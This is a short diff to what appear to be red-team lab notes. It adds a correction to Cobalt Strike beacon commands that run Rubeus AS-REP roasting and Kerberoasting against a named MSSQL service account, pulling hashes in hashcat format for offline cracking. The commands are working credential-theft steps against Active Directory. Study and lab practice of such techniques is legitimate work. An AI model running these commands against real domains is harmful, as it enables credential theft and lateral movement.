@@ -71,6 +71,9 @@ beacon> execute-assembly C:\Tools\ADSearch\ADSearch\bin\Release\ADSearch.exe -s 
 	[+] samaccountname       : mssql_svc
 [...]
 
+> THESE COMMANDS WILL GET THE SPN ACCOUNT NOT THE AD USER
+CHANGE /spn TO /user and just put the username
+
 beacon> execute-assembly C:\Tools\Rubeus\Rubeus\bin\Release\Rubeus.exe asreproast /spn:MSSQLSvc/lon-sql-1.contoso.com:1433 /format:hashcat /nowrap
 
 beacon> execute-assembly C:\Tools\Rubeus\Rubeus\bin\Release\Rubeus.exe kerberoast /spn:MSSQLSvc/lon-sql-1.contoso.com:1433 /format:hashcat /simple /nowrap
